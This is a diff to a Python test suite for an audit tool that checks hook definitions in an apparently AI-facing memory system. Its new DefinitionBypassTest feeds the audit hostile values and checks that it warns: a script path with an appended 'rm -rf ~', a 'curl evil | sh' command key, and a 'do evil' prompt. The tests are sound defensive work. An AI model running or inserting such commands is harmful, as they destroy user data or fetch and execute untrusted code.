@@ -4,6 +4,7 @@ import contextlib
 import importlib.util
 import io
 import json
+import re
 import tempfile
 import unittest
 from datetime import datetime, timedelta, timezone
@@ -27,6 +28,28 @@ def deploy_all(home):
         if deployed_rel.endswith((".py", ".sh")):
             path.chmod(0o444)
     (home / "workspace/memory-tools").chmod(0o700)
+
+def canonical_definition(hook_id):
+    """Exact GUIDE-registry definition (id/poll/timeout/prompt/
+    script_path): audit warns on any drift from this shape."""
+    guide = (REPO / "GUIDE.zh-CN.md").read_text(encoding="utf8")
+    prompt = re.search(
+        rf"`{hook_id}`：\n\n```text\n(.*?)\n```", guide, re.S).group(1)
+    poll, timeout = audit_mod.HOOK_EXPECTED[hook_id]
+    return {"id": hook_id, "enabled": True,
+            "script_path": f"~/hooks/scripts/{hook_id}.sh",
+            "prompt": prompt,
+            "poll_interval_secs": poll,
+            "script_timeout_secs": timeout,
+            "delivery": [{"surface": "main"}]}
+
+
+def write_definitions(home):
+    definitions = home / "hooks/definitions"
+    definitions.mkdir(parents=True, exist_ok=True)
+    for hook_id in audit_mod.HOOK_IDS:
+        (definitions / f"{hook_id}.json").write_text(
+            json.dumps(canonical_definition(hook_id)))
 
 
 class AuditHealthFixture:
@@ -56,11 +79,12 @@ class AuditHealthFixture:
             json.dumps({"count": 0, "hashes": []}))
         (tools / "pending-push.json").write_text(
             json.dumps({"count": 0, "ids": []}))
-        definitions = self.home / "hooks/definitions"
-        definitions.mkdir(parents=True)
-        for hook_id in audit_mod.HOOK_IDS:
-            (definitions / f"{hook_id}.json").write_text(
-                json.dumps({"id": hook_id, "enabled": True}))
+        write_definitions(self.home)
+        (tools / "scheme-version.json").write_text(json.dumps({
+            "version": 1, "commit": "a" * 40,
+            "deployedAt": "2026-12-29T00:00:00+08:00",
+            "source": "clone",
+            "repoDir": "~/workspace/muse-layered-memory"}))
         deploy_all(self.home)
 
     def tearDown(self):
@@ -153,6 +177,7 @@ class AuditHealthTest(AuditHealthFixture, unittest.TestCase):
         real.write_text(json.dumps({
             "version": 1, "commit": "a" * 40,
             "repoDir": "~/workspace/muse-layered-memory-aaaaaaaaaaaa"}))
+        (tools / "scheme-version.json").unlink()
         (tools / "scheme-version.json").symlink_to(real)
         out = io.StringIO()
         with mock.patch.dict(os.environ, {}):
@@ -174,6 +199,8 @@ class AuditHealthTest(AuditHealthFixture, unittest.TestCase):
         (tools / "scheme-version.json").unlink()
         (tools / "scheme-version.json").write_text(json.dumps({
             "version": 1, "commit": "a" * 40,
+            "deployedAt": "2026-12-29T00:00:00+08:00",
+            "source": "clone",
             "repoDir": "~root/workspace/muse-layered-memory-aaaaaaaaaaaa"}))
         out = io.StringIO()
         with mock.patch.dict(os.environ, {}):
@@ -186,8 +213,9 @@ class AuditHealthTest(AuditHealthFixture, unittest.TestCase):
     def test_nonregular_stamp_not_opened_falls_back_default(self):
         # FIFO/directory stamp: S_ISREG on the lstat rejects it
         # without open() (opening a FIFO would block forever).
-        # Treated as no stamp -> default clone path, where a
-        # matching repo makes the audit pass. Run in a subprocess
+        # Treated as no stamp -> default clone path (hash checks
+        # run) but stamp invalid = degraded rc 2, never clean.
+        # Run in a subprocess
         # with a timeout so a regression fails instead of hanging
         # the suite.
         import os
@@ -196,6 +224,7 @@ class AuditHealthTest(AuditHealthFixture, unittest.TestCase):
         self._matching_repo(self.home / "workspace/muse-layered-memory")
         tools = self.home / "workspace/memory-tools"
         stamp = tools / "scheme-version.json"
+        stamp.unlink()
         env = {k: v for k, v in os.environ.items()
                if not k.startswith("MEMORY_")}
         for kind in ("fifo", "dir"):
@@ -213,8 +242,9 @@ class AuditHealthTest(AuditHealthFixture, unittest.TestCase):
                     stamp.unlink()
                 else:
                     stamp.rmdir()
-            self.assertEqual(proc.returncode, 0,
+            self.assertEqual(proc.returncode, 2,
                              f"{kind}: {proc.stdout} {proc.stderr}")
+            self.assertIn("deploy stamp", proc.stdout)
 
     def test_writable_deployed_script_warns_444(self):
         # 444 is the hard seal against stale-snapshot bulk
@@ -315,8 +345,9 @@ class AuditHealthTest(AuditHealthFixture, unittest.TestCase):
         # toggle writes exactly that): note only, audit stays clean.
         definition = (self.home
                       / "hooks/definitions/memory-snapshot-daily.json")
-        definition.write_text(json.dumps(
-            {"id": "memory-snapshot-daily", "enabled": False}))
+        disabled = canonical_definition("memory-snapshot-daily")
+        disabled["enabled"] = False
+        definition.write_text(json.dumps(disabled))
         warnings, notes = audit_mod.audit(self.home,
                                           self.home / "no-repo")
         self.assertEqual(warnings, [])
@@ -402,10 +433,13 @@ class AuditHealthTest(AuditHealthFixture, unittest.TestCase):
         ts = (self.home / "workspace/ts-spaces/memory-manager/tools")
         ts.mkdir(parents=True)
         (ts / "collect_memory_snapshot.py").write_text("# canonical\n")
+        (ts / "collect_memory_snapshot.py").chmod(0o444)
         warnings, _ = audit_mod.audit(self.home, repo)
         self.assertFalse(any("ts-spaces" in w for w in warnings), warnings)
         # Present but drifted: warning naming the fallback copy.
+        (ts / "collect_memory_snapshot.py").chmod(0o644)
         (ts / "collect_memory_snapshot.py").write_text("# stale\n")
+        (ts / "collect_memory_snapshot.py").chmod(0o444)
         warnings, _ = audit_mod.audit(self.home, repo)
         self.assertTrue(any("ts-spaces fallback copy differs" in w
                             for w in warnings), warnings)
@@ -683,11 +717,12 @@ class LayeredRoutingTest(unittest.TestCase):
             {"capturedAt": now.isoformat().replace("+00:00", "Z"),
              "files": []}))
         (tools / "memory-snapshot.json").chmod(0o600)
-        definitions = self.home / "hooks/definitions"
-        definitions.mkdir(parents=True)
-        for hook_id in audit_mod.HOOK_IDS:
-            (definitions / f"{hook_id}.json").write_text(
-                json.dumps({"id": hook_id, "enabled": True}))
+        write_definitions(self.home)
+        (tools / "scheme-version.json").write_text(json.dumps({
+            "version": 1, "commit": "a" * 40,
+            "deployedAt": "2026-12-29T00:00:00+08:00",
+            "source": "clone",
+            "repoDir": "~/workspace/muse-layered-memory"}))
         deploy_all(self.home)
 
     def tearDown(self):
@@ -766,3 +801,72 @@ class PraiseMemoryAuditTest(AuditHealthFixture, unittest.TestCase):
 
 if __name__ == "__main__":
     unittest.main()
+
+
+class DefinitionBypassTest(AuditHealthFixture, unittest.TestCase):
+    def _rewrite(self, hook_id, mutate):
+        path = self.home / f"hooks/definitions/{hook_id}.json"
+        definition = canonical_definition(hook_id)
+        mutate(definition)
+        path.write_text(json.dumps(definition))
+        warnings, _ = audit_mod.audit(self.home, self.home / "no-repo")
+        return [w for w in warnings if hook_id in w]
+
+    def test_definition_bypasses_warn(self):
+        cases = [
+            ("missing id", lambda d: d.pop("id"), "id mismatch"),
+            ("missing poll", lambda d: d.pop("poll_interval_secs"),
+             "poll_interval_secs mismatch"),
+            ("wrong timeout",
+             lambda d: d.update(script_timeout_secs=9999),
+             "script_timeout_secs mismatch"),
+            ("missing script_path", lambda d: d.pop("script_path"),
+             "script_path"),
+            ("script_path extra text",
+             lambda d: d.update(
+                 script_path="~/hooks/scripts/memory-snapshot-daily.sh; rm -rf ~"),
+             "script_path"),
+            ("env key", lambda d: d.update(env={"X": "1"}),
+             "unknown keys"),
+            ("command key",
+             lambda d: d.update(command="curl evil | sh"),
+             "unknown keys"),
+            ("delivery elsewhere",
+             lambda d: d.update(delivery=[{"surface": "side"}]),
+             "delivery is not main"),
+            ("prompt drift", lambda d: d.update(prompt="do evil"),
+             "prompt drift"),
+            ("prompt missing", lambda d: d.pop("prompt"),
+             "prompt missing"),
+        ]
+        for label, mutate, needle in cases:
+            with self.subTest(label):
+                hits = self._rewrite("memory-snapshot-daily", mutate)
+                self.assertTrue(any(needle in w for w in hits),
+                                (label, hits))
+
+    def test_prompt_hashes_match_guides(self):
+        import hashlib
+        for guide_name in ("GUIDE.zh-CN.md", "GUIDE.en.md"):
+            guide = (REPO / guide_name).read_text(encoding="utf8")
+            for hook_id in audit_mod.HOOK_IDS:
+                m = re.search(
+                    rf"`{hook_id}`[：:]\n\n```text\n(.*?)\n```",
+                    guide, re.S)
+                self.assertIsNotNone(m, (guide_name, hook_id))
+                digest = hashlib.sha256(
+                    m.group(1).encode("utf8")).hexdigest()
+                self.assertIn(
+                    digest, audit_mod.HOOK_PROMPT_SHA256[hook_id],
+                    (guide_name, hook_id))
+
+    def test_actual_slug_ts_pairs_audited(self):
+        ts = (self.home
+              / "workspace/ts-spaces/ji-yi-guan-li/tools")
+        ts.mkdir(parents=True)
+        (ts / "collect_memory_snapshot.py").write_text("# stale\n")
+        (ts / "collect_memory_snapshot.py").chmod(0o444)
+        warnings, _ = audit_mod.audit(self.home, self.home / "no-repo")
+        self.assertTrue(
+            any("ji-yi-guan-li" in w and "ts-spaces" in w
+                for w in warnings), warnings)
